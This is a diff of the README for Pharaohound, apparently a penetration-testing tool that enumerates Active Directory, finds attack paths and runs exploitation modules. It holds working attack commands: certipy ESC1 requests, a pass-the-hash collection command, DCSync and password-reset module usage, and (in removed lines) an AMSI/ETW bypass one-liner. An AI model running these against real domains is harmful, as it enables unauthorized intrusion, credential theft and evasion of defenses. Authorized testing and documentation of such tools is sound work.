-  ☥ pharaohound> set domain CORP.LOCAL
-  [✓] domain → CORP.LOCAL
-
-  ☥ pharaohound> set username jsmith
-  [✓] username → jsmith
-
-  ☥ pharaohound> set password P@ssw0rd!
-  [✓] password → ********
-
-  ☥ pharaohound> collect
-  [☥] Connecting to 10.10.10.10…
-    Auth: NTLM (CORP.LOCAL\jsmith)
-  [✓] Connected! Domain: CORP.LOCAL (SID: S-1-5-21-...)
-
-    ☥  PHARAOHOUND DATA COLLECTION
-  [✓] Domains: 1 objects (0.2s)
-  [✓] Users: 847 objects (1.3s)
-  [✓] Groups: 312 objects (0.8s)
-  [✓] Computers: 156 objects (0.6s)
-  [✓] Gpos: 28 objects (0.1s)
-  [✓] Ous: 45 objects (0.1s)
-  [✓] Containers: 19 objects (0.1s)
-  [✓] Cas: 2 objects (0.1s)
-  [✓] Certtemplates: 34 objects (0.2s)
-
-  [✓] Collection complete in 3.5s
-  [✓] Collection archived → 20260625_corp_local_pharaohound.zip (245.3 KB)
-
-  Start analysis on collected data? [Y/n]: y
-
-  [☥] Running analyzers…
-  [CRITICAL] dangerous_acls                   (1,247 items)
-  [CRITICAL] unconstrained_delegation         (3 items)
-  [HIGH    ] AD CS Misconfigurations          (5 items)
-  ...
-
-  [✓] Analysis complete: 12 findings, 8 attack paths, 15 recommendations
-
-  ☥ pharaohound(CORP.LOCAL) ✓> paths
-  Attack Paths (8):
-      1. [CRITICAL] Administrator Session Hijack via LSASS mini-dump  🟢 SILENT
-      2. [HIGH] Domain Takeover via AD CS ESC1 Misconfiguration  🟡 LOW
-      3. [HIGH] RBCD via Machine Account Quota  🟡 LOW
-      ...
-
-  ☥ pharaohound(CORP.LOCAL) ✓> path 2
-  Path 2: Domain Takeover via AD CS ESC1 Misconfiguration
-  Severity: HIGH  🟡 LOW
-  Summary: Request a certificate for Domain Admin via ESC1 Template
-  Steps:
-    1. You control a low-priv user (jsmith@CORP.LOCAL).
-    2. Query vulnerable templates with: certipy find -u jsmith@CORP.LOCAL -p 'P@ssw0rd!' -dc-ip 10.10.10.10
-    3. Request the certificate: certipy req -u jsmith@CORP.LOCAL -p 'P@ssw0rd!' ...
-
-  ☥ pharaohound(CORP.LOCAL) ✓> export html ./reports
-  [✓] HTML report: ./reports/pharaohound_report_20260625_155142.html
-
-  ☥ pharaohound(CORP.LOCAL) ✓> exit
-  [☥] Exiting Pharaohound.
-```
-
-### Example Session: Load Existing Data
-
-```text
-  ☥ pharaohound> load ./loot/bloodhound_data/
-  [⚱] Loading data from: ./loot/bloodhound_data/
-
-  [✓] bloodhound_users.json  (users: 847 objects, backend=ijson)
-  [✓] bloodhound_groups.json (groups: 312 objects, backend=ijson)
-  ...
-  [✓] Loaded 1424 objects from CORP.LOCAL
-
-  ☥ pharaohound(CORP.LOCAL)> analyze
-  [☥] Running analyzers…
-  ...
-
-  ☥ pharaohound(CORP.LOCAL) ✓> recs
-```
-
----
-
-## 🔌 Data Collection
-
-Pharaohound v2.0 includes its own LDAP-based data collector — no need for external tools.
-
-### CLI Collection
+### Data collection
 
 ```bash
 # Full collection with NTLM auth
-pharaohound collect \
-    --target 10.10.10.10 \
-    --user jsmith \
-    --pass 'P@ssw0rd!' \
-    --domain CORP.LOCAL \
-    --method All \
-    --output ./loot/
+pharaohound collect -t 10.10.10.10 -u jsmith -p 'P@ssw0rd!' -d CORP.LOCAL --method All -o ./loot/
 
-# DC-only collection (fast, minimal queries)
+# Fast DC-only collection
 pharaohound collect -t 10.10.10.10 -u admin -p pass -d CORP.LOCAL --method DCOnly
 
 # Certificate Services only
 pharaohound collect -t 10.10.10.10 -u admin -p pass -d CORP.LOCAL --method CertServices
 
-# Collect and auto-analyze
-pharaohound collect -t 10.10.10.10 -u admin -p pass -d CORP.LOCAL --analyze
+# Pass-the-hash over Kerberos
+pharaohound collect -t 10.10.10.10 -u admin -H :31d6cfe0d16ae931b73c59d7e0c089c0 -d CORP.LOCAL
 
-# Save as individual JSON files (no ZIP)
-pharaohound collect -t 10.10.10.10 -u admin -p pass -d CORP.LOCAL --no-zip
-
-# Use LDAPS (SSL/TLS)
-pharaohound collect -t 10.10.10.10 -u admin -p pass -d CORP.LOCAL --secure
-
-# Custom DNS server
-pharaohound collect -t 10.10.10.10 -u admin -p pass -d CORP.LOCAL --dns-server 10.10.10.10
+# LDAPS with a custom DNS server, then auto-analyze
+pharaohound collect -t 10.10.10.10 -u admin -p pass -d CORP.LOCAL --secure --dns-server 10.10.10.10 --analyze
 ```
 
-### Collection Methods
+**Collection methods**
 
-| Method | Objects Collected |
+| Method | Objects collected |
 |---|---|
 | `All` | Users, Groups, Computers, Domains, GPOs, OUs, Containers, CAs, CertTemplates, ACLs |
 | `Default` | Users, Groups, Computers, Domains, GPOs, OUs, Containers |
@@ -611,218 +246,220 @@ pharaohound collect -t 10.10.10.10 -u admin -p pass -d CORP.LOCAL --dns-server 1
 | `Trusts` | Domains (with trust enumeration) |
 | `Container` | OUs, Containers, GPOs |
 | `CertServices` | CAs, CertTemplates |
-| `ACL` | Security descriptor parsing |
-
-### Output Format
-Collected data is saved as **standard BloodHound JSON files** with proper `meta` blocks — compatible with both Pharaohound's parsers and the BloodHound GUI. Files are archived into a ZIP by default (`--no-zip` for individual files).
+| `ACL` | Security-descriptor (DACL) parsing |
 
 ---
 
-## ⚙ Playbook Variable Interpolation (`--vars`)
+## Exploring the directory
 
-Pharaohound allows operators to supply a variables file to replace default command placeholders (`<DC_IP>`, `<PASSWORD>`, `<TARGET_USER>`) dynamically.
+Once data is loaded, explore the environment directly from the shell — no GUI required.
 
-**Example `vars.json`:**
+```text
+☥ pharaohound (SUPPORT.HTB) ✓> nodes group
+  Objects (49):
+      1. [group] Account Operators@SUPPORT.HTB (ADMIN, HIGH-VALUE)
+      2. [group] Administrators@SUPPORT.HTB (ADMIN, HIGH-VALUE)
+      3. [group] Backup Operators@SUPPORT.HTB (ADMIN, HIGH-VALUE)
+      ...
+
+☥ pharaohound (SUPPORT.HTB) ✓> find admin
+  Matches:
+    - [user]  Administrator@SUPPORT.HTB (ADMIN)
+    - [group] Domain Admins@SUPPORT.HTB (ADMIN, HIGH-VALUE)
+    - [group] Enterprise Admins@SUPPORT.HTB (ADMIN, HIGH-VALUE)
+
+☥ pharaohound (SUPPORT.HTB) ✓> info SUPPORT-DC.SUPPORT.HTB
+  Name: SUPPORT-DC.SUPPORT.HTB
+  Type: COMPUTER   OS: Windows Server 2019 Standard   Enabled: True
+  Inbound ACEs (12):
+    - SHARED SUPPORT ACCOUNTS@SUPPORT.HTB holds GenericAll
+    - ENTERPRISE ADMINS@SUPPORT.HTB holds GenericAll
+    ...
+```
+
+**Reachability analysis.** Tell the framework which account(s) you control; it computes the
+transitive closure and filters findings and paths to what is actually exploitable from that
+position.
+
+```text
+☥ pharaohound (SUPPORT.HTB)> compromised add support
+  [✓] Marked support as compromised. Run `analyze` to recalculate reachable paths.
+```
+
+**Sessions.** `save`, `restore`, and `sessions` persist and reload your working state (variables,
+footholds, findings, paths, and recommendations) under `~/.pharaohound/sessions/`.
+
+---
+
+## Analyzers
+
+Pharaohound ships 30+ analyzers. Highlights:
+
+**Kerberos & authentication** — Kerberoastable and AS-REP-roastable accounts, targeted
+Kerberoasting, and Golden/Silver ticket exposure.
+
+**Delegation** — unconstrained and constrained delegation, and gMSA password readers.
+
+**AD CS (ESC1–ESC13)** — enrollee-supplies-subject, Any-Purpose EKU, enrollment-agent
+impersonation, template/PKI write permissions, `EDITF_ATTRIBUTESUBJECTALTNAME2`, ManageCA/Cert
+abuse, NTLM relay, weak subject mapping, and related certificate misconfigurations.
+
+**ACL & Group Policy** — dangerous ACLs (`GenericAll`, `WriteDacl`, `WriteOwner`,
+`ForceChangePassword`, …), GPO abuse, self-add-to-group, and high-value group membership.
+
+**Domain & trust** — external/forest trust issues, SID-history abuse, and machine-account-quota
+(RBCD viability).
+
+**Azure / Entra ID** — hybrid sync takeover, AppRole/owner abuse, Seamless SSO, and PRT-related
+paths.
+
+**Infrastructure & hygiene** — SCCM/WSUS/Exchange abuse paths, LAPS/GPP exposure, outdated operating
+systems, password-policy weaknesses, and honeytoken detection.
+
+Run `pharaohound --list-analyzers` to see the full set.
+
+---
+
+## Exploitation modules
+
+Pharaohound includes a modular exploitation engine (14 modules) that maps BloodHound edges to live
+AD attacks, runnable from the shell via `exploit <module>`. Each module provides a configurable
+options system, prerequisite checks, the exploitation step, optional rollback, and structured
+output.
+
+| Module | BloodHound edge | Severity | Technique |
+|---|---|---|---|
+| `DCSync` | DCSync | Critical | Credential dump via AD replication |
+| `GetChanges` | GetChanges/All | Critical | Targeted DRSUAPI replication |
+| `GenericAll` | GenericAll | Critical | Multi-technique dispatcher |
+| `GenericWrite` | GenericWrite | High | SPN hijack, RBCD, script path, group self-add |
+| `WriteOwner` | WriteOwner | High | Ownership takeover → DACL modification |
+| `WriteDacl` | WriteDacl | High | Arbitrary ACE injection |
+| `Owns` | Owns | High | Owner-privilege DACL manipulation |
+| `ForceChangePassword` | ForceChangePassword | High | LDAP / SAMR password reset |
+| `AddMembers` | AddMembers | High | Inject a principal into a group |
+| `AddSelf` | AddSelf | High | Self-enrollment into a group |
+| `MemberOf` | MemberOf | High | Group membership analysis + injection |
+| `AllExtendedRights` | AllExtendedRights | High | Auto-detect → reset / RBCD / gMSA read |
+| `ReadGMSAPassword` | ReadGMSAPassword | High | Extract gMSA credentials |
+| `Contains` | Contains | Medium | OU/container object manipulation |
+
+> [!CAUTION]
+> Exploitation modules make **real changes** to Active Directory (password resets, group
+> membership, ACL edits). Run them only within an authorized engagement, keep a record of every
+> change, and use `rollback` where supported to restore the prior state.
+
+New modules are discovered automatically — drop a `pharaohound/modules/<name>.py` file that
+subclasses `ExploitModule` and it becomes available at runtime.
+
+---
+
+## Playbook variables & evasion
+
+Supply a JSON variables file to replace command placeholders (`<DC_IP>`, `<PASSWORD>`,
+`<TARGET_USER>`, …) so playbooks are copy‑paste ready:
+
 ```json
 {
   "domain_controller": "10.10.10.10",
   "dc_hostname": "DC01.CORP.LOCAL",
-  "attacker_host": "10.10.14.5",
   "compromised_password": "Password123!",
-  "target_user": "Administrator",
-  "controlled_computer": "EVIL-WORKSTATION$"
+  "target_user": "Administrator"
 }
 ```
 
-**Running with Variables:**
 ```bash
-pharaohound testCase --all --vars vars.json
+pharaohound ./loot --all --vars vars.json             # interpolate placeholders
+pharaohound ./loot --all --vars vars.json --evasion   # also prepend AMSI/ETW bypasses to PS playbooks
 ```
 
-### Before and After Interpolation
+In the interactive shell, variables set with `set` are reused automatically by the collector and by
+every generated command.
 
-**Without `--vars`:**
+---
+
+## Reporting
+
+Pharaohound produces three report formats:
+
+- **Console** — Rich tables and panels (ASCII fallback with `--no-rich`).
+- **Text** — a plain-text summary for notes and tickets.
+- **HTML** — a self-contained interactive Vis.js graph with node/edge inspection, searchable
+  topology, attack-path chains, and copyable playbooks.
+
 ```bash
-python3 PetitPotam.py -u '<DOMAIN_USER>' -p '<PASSWORD>' <UD_HOST> <DC_IP>
-```
-
-**With `--vars`:**
-```bash
-python3 PetitPotam.py -u 'Administrator' -p 'Password123!' <UD_HOST> 10.10.10.10
-```
-
-### Combining Variables with Evasion (`--evasion`)
-```bash
-pharaohound testCase --all --vars vars.json --evasion
-```
-Pharaohound fills in passwords/IPs *and* injects AMSI/ETW bypasses into PowerShell playbooks:
-
-```powershell
-[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true); [Reflection.Assembly]::LoadWithPartialName('System.Core').GetType('System.Diagnostics.Eventing.EventProvider').GetField('m_enabled','NonPublic,Instance').SetValue([System.Diagnostics.Eventing.EventProvider],0); Add-DomainGroupMember -Identity '<TARGET_GROUP>' -Members 'Administrator'
-```
-
-### Framework Shell Variables
-In the interactive shell, variables are set with `set` and automatically used by the collector and all playbook commands:
-```text
-  ☥ pharaohound> set dc_ip 10.10.10.10
-  ☥ pharaohound> set password P@ssw0rd!
-  ☥ pharaohound> set target_user Administrator
-  ☥ pharaohound> options
-  Framework Variables:
-    dc_ip         = 10.10.10.10
-    password      = ********
-    target_user   = Administrator
+pharaohound ./loot --all --format html -o ./reports/
 ```
 
 ---
 
-## ☥ List of Built-In Analyzers
+## Compatibility
 
-Pharaohound executes a comprehensive suite of **30+ automated diagnostic analyzers**:
-
-### 🔑 Kerberos & Authentication Attacks
-*   **Kerberoastable Users**: Identifies SPN-enabled accounts, prioritizing those in high-value groups.
-*   **ASREP-Roasting**: Finds accounts with Kerberos pre-authentication disabled.
-*   **Advanced Kerberos Evasion**: Detects AS-REP Roasting downgrades and Pass-the-Certificate (PTC) pathways.
-*   **Ticket Forging**: Detects Golden/Silver ticket forging capabilities via compromised `krbtgt` or service accounts.
-
-### 🛡 Delegation Abuse
-*   **Unconstrained Delegation**: Finds computers where Kerberos ticket harvesting is possible.
-*   **Constrained Delegation**: Identifies delegation paths with S4U2Self/S4U2Proxy chains.
-*   **gMSA Password Readers**: Detects accounts authorized to read managed passwords of Group Managed Service Accounts.
-
-### 🎫 Active Directory Certificate Services (AD CS)
-*   **AD CS Certificate Abuse (ESC1–ESC13)**: Detects all known certificate abuse paths including:
-    - ESC1: Enrollee supplies subject with client auth
-    - ESC2: Any Purpose EKU wildcard
-    - ESC3: Enrollment Agent impersonation
-    - ESC4: Write permissions on templates
-    - ESC5: Weak PKI container permissions
-    - ESC6: `EDITF_ATTRIBUTESUBJECTALTNAME2` flag
-    - ESC7: ManageCA/ManageCertificates abuse
-    - ESC8: NTLM Relay to HTTP enrollment
-    - ESC9: Weak subject mapping rules
-    - ESC10: Registry-level certificate mapping
-    - ESC11: CA RPC encryption disabled
-    - ESC12: YubiHSM plaintext credentials
-    - ESC13: Policy OID group mapping
-
-### ☁ Azure & Hybrid Entra ID Abuse
-*   **Azure Hybrid Paths**: Azure AD Connect Sync takeover, AppRole/Owner abuse, VM Contributor pivots.
-*   **Advanced Azure**: Seamless SSO (AZUREADSSOACC) abuse, Primary Refresh Token extraction, Intune MDM pushes, Cross-Tenant B2B abuse.
-
-### 🏗 Group Policy & Active Directory Structure
-*   **Dangerous ACLs**: `GenericAll`, `WriteDacl`, `WriteOwner`, `ForceChangePassword`, and more.
-*   **GPO Abuse**: Misconfigured GPOs linked to sensitive OUs.
-*   **Self-Add to Group**: Accounts with permissions to add themselves to groups.
-*   **Domain Trusts**: External/foreign trust vulnerability paths, Cross-Forest SID History hopping.
-*   **Machine Account Quota (MAQ)**: `ms-DS-MachineAccountQuota` for RBCD viability.
-
-### ⚙ Infrastructure, Stealth & Persistence
-*   **Infrastructure Abuse**: SCCM/MECM, WSUS, Exchange Trusted Subsystem takeover paths.
-*   **GPP & LAPS**: Legacy `cpassword` exposure and Windows LAPS v2 decryption paths.
-*   **AD Architecture & Stealth**: Bastion Forest PAM Trusts, WebClient Coercion, DCSync stealth targets.
-*   **Advanced Persistence**: Skeleton Key, Malicious SSPs on Domain Controllers.
-*   **Honeytoken Filtering**: Detects decoy accounts to prevent triggering defense alerts.
-*   **OS Vulnerabilities**: Outdated or vulnerable Windows OS versions.
-*   **Password Policy**: Password age, expiry flags, and policy analysis.
+Pharaohound reads SharpHound/BloodHound JSON collections and writes SharpHound-style JSON (with
+`meta` blocks) that its own engine ingests. Field-name conventions vary across SharpHound/BloodHound
+versions; if an analyzer returns no data on a third-party collection, confirm the collection's
+schema version. For full multi-hop graph queries, import your data into the BloodHound GUI.
 
 ---
 
-## ⚔ Auto-Exploitation Modules
+## Dependencies
 
-Pharaohound v2.0 includes a **modular exploitation engine** with 14 modules that execute real Active Directory attacks directly from the framework shell. Each module maps to a BloodHound edge and provides:
-
-- **Options system** — Configurable parameters with defaults, validation, and choices
-- **Prerequisites check** — Verifies dependencies, LDAP connectivity, and required arguments
-- **Exploitation** — Performs the actual AD modification via LDAP, DRSUAPI, or CLI tools
-- **Rollback** — Reverts changes where possible (group membership, DACL edits, etc.)
-- **Structured output** — Consistent `ExploitOutput` with success/failure, data, and artifacts
-
-### Module Reference
-
-| Module | BloodHound Edge | Severity | Attack Vector |
-|---|---|---|---|
-| **DCSync** | `DCSync` | CRITICAL | Credential dump via AD replication (impacket secretsdump) |
-| **GetChanges** | `GetChanges/All` | CRITICAL | Targeted DRSUAPI replication for specific objects |
-| **GenericAll** | `GenericAll` | CRITICAL | Multi-technique dispatcher (password reset, RBCD, DCSync, etc.) |
-| **GenericWrite** | `GenericWrite` | HIGH | SPN hijack, script path, RBCD, group self-add, description backdoor |
-| **WriteOwner** | `WriteOwner` | HIGH | Ownership takeover → DACL modification → full control |
-| **WriteDacl** | `WriteDacl` | HIGH | Arbitrary ACE injection (GenericAll, DCSync rights) |
-| **Owns** | `Owns` | HIGH | Owner-privilege DACL manipulation |
-| **ForceChangePassword** | `ForceChangePassword` | HIGH | LDAP `unicodePwd` or SAMR password reset |
-| **AddMembers** | `AddMembers` | HIGH | Inject a principal into a privileged group |
-| **AddSelf** | `AddSelf` | HIGH | Self-enrollment into a target group |
-| **MemberOf** | `MemberOf` | HIGH | Group membership analysis + group injection |
-| **AllExtendedRights** | `AllExtendedRights` | HIGH | Auto-detects target type → password reset, RBCD, gMSA read |
-| **ReadGMSAPassword** | `ReadGMSAPassword` | HIGH | Extract gMSA NT hashes from `msDS-ManagedPassword` |
-| **Contains** | `Contains` | MEDIUM | OU/container abuse — move objects, create backdoors, GPO analysis |
-
-### Usage from the Framework Shell
-
-```text
-  ☥ pharaohound(CORP.LOCAL) ✓> modules
-  Available Exploit Modules (14):
-    DCSync                  Credential dump via AD replication         CRITICAL
-    GenericAll              Multi-technique GenericAll dispatcher      CRITICAL
-    ForceChangePassword     Reset a user's password via LDAP/SAMR     HIGH
-    AddMembers              Add a principal to a target group          HIGH
-    ...
-
-  ☥ pharaohound(CORP.LOCAL) ✓> exploit ForceChangePassword
-  [☥] Module: ForceChangePassword
-  [☥] Options:
-    target_user    (required)   Target user SAM account name
-    new_password   (optional)   New password (auto-generated if omitted)
-    method         (optional)   'ldap' or 'samr' (default: ldap)
-    domain         (optional)   Target domain FQDN
-    dc_ip          (optional)   Domain Controller IP
-
-  Set option 'target_user': svc_backup
-  [☥] Checking prerequisites...
-  [✓] Prerequisites met.
-  [☥] Exploiting...
-  [✓] Password changed for 'svc_backup'. New password: xK9#mP2!qR7...
-```
-
-### Module Architecture
-
-All modules inherit from `ExploitModule` (defined in `pharaohound/modules/base.py`) and implement:
-
-```python
-class MyModule(ExploitModule):
-    name = "MyModule"
-    edge_type = "BloodHoundEdgeName"
-    severity = Severity.HIGH
-
-    def _register_options(self):           # Define configurable parameters
-    def check_prerequisites(self, **kw):   # Verify environment is ready
-    def exploit(self, **kw):               # Execute the attack
-    def rollback(self, **kw):              # Revert changes (if possible)
-```
-
-The `ModuleRegistry` auto-discovers all modules at runtime via `pkgutil`, enabling drop-in extensibility — add a new `.py` file to `pharaohound/modules/` and it's automatically available.
-
----
-
-## 🔧 Dependencies
-
-| Package | Required | Purpose |
+| Package | Role | Notes |
 |---|---|---|
-| `ijson>=3.1` | Optional¹ | Streaming JSON parser for large files |
-| `rich>=13.0` | Optional¹ | Rich terminal tables and panels |
-| `ldap3>=2.9` | Required for `collect` | LDAP client for AD enumeration |
-| `dnspython>=2.3` | Optional | Custom DNS server support |
-| `impacket>=0.11` | Optional | Kerberos TGT retrieval for smart auth fallback |
-
-¹ Falls back to built-in alternatives if not installed. Included in default `pip install .`.
+| `ijson>=3.1` | Streaming JSON parser | Falls back to a built-in reader if absent |
+| `rich>=13.0` | Console tables/panels | ASCII fallback with `--no-rich` |
+| `ldap3>=2.9` | LDAP client | Required for `collect` |
+| `dnspython>=2.3` | DNS resolution | Enables `--dns-server` and SRV lookups |
+| `impacket>=0.11` | Kerberos TGT / PtH | Used by the auth fallback and some modules |
 
 ---
 
-## 📜 License
+## Project layout
 
-This project is released under the **MIT License**. See [LICENSE](LICENSE) for details.
+```text
+pharaohound/
+├── cli.py                 # CLI parsing, subcommands, analysis pipeline
+├── shell.py               # Interactive framework shell (primary interface)
+├── parsers.py             # Streaming, parallel JSON ingestion
+├── models.py              # AD/Azure object models and the ObjectStore
+├── graph.py               # Graph traversal and ACL-closure helpers
+├── reachability.py        # Foothold reachability filtering
+├── attack_paths.py        # Attack-path construction and OpSec scoring
+├── recommendations.py     # Prioritized remediation/exploitation guidance
+├── intelligence.py        # Per-edge explanations and playbook templates
+├── tactical.py            # Variable interpolation + evasion engine
+├── noob.py                # Plain-English simplification mode
+├── collector/             # LDAP collection engine (client, enumerators, output)
+├── analyzers/             # 30+ auto-discovered analyzer plugins
+├── modules/               # 14 auto-discovered exploitation modules
+└── reporters/             # Console, text, and HTML reporters
+```
 
-## 👤 Author
+---
+
+## Responsible use
+
+Pharaohound is intended for lawful, authorized security testing and education only — for example
+penetration tests with a signed scope, red-team engagements, CTF competitions, and lab research.
+Running it against systems without explicit authorization may be illegal. The authors accept no
+liability for misuse or for any damage caused by this software. By using Pharaohound you agree to
+use it responsibly and within the bounds of the law and your engagement rules.
+
+---
+
+## Contributing
+
+Issues and pull requests are welcome. The analyzer and module registries auto-discover new plugins,
+so adding a check or technique is a single-file drop-in — see `analyzers/base.py` and
+`modules/base.py` for the interfaces. Please keep contributions focused and include a clear
+description of the behavior and the data shape they rely on.
+
+---
+
+## License
+
+Released under the [MIT License](LICENSE).
+
+## Author
 
 **Asbawy** — [@Asbawy](https://github.com/Asbawy)
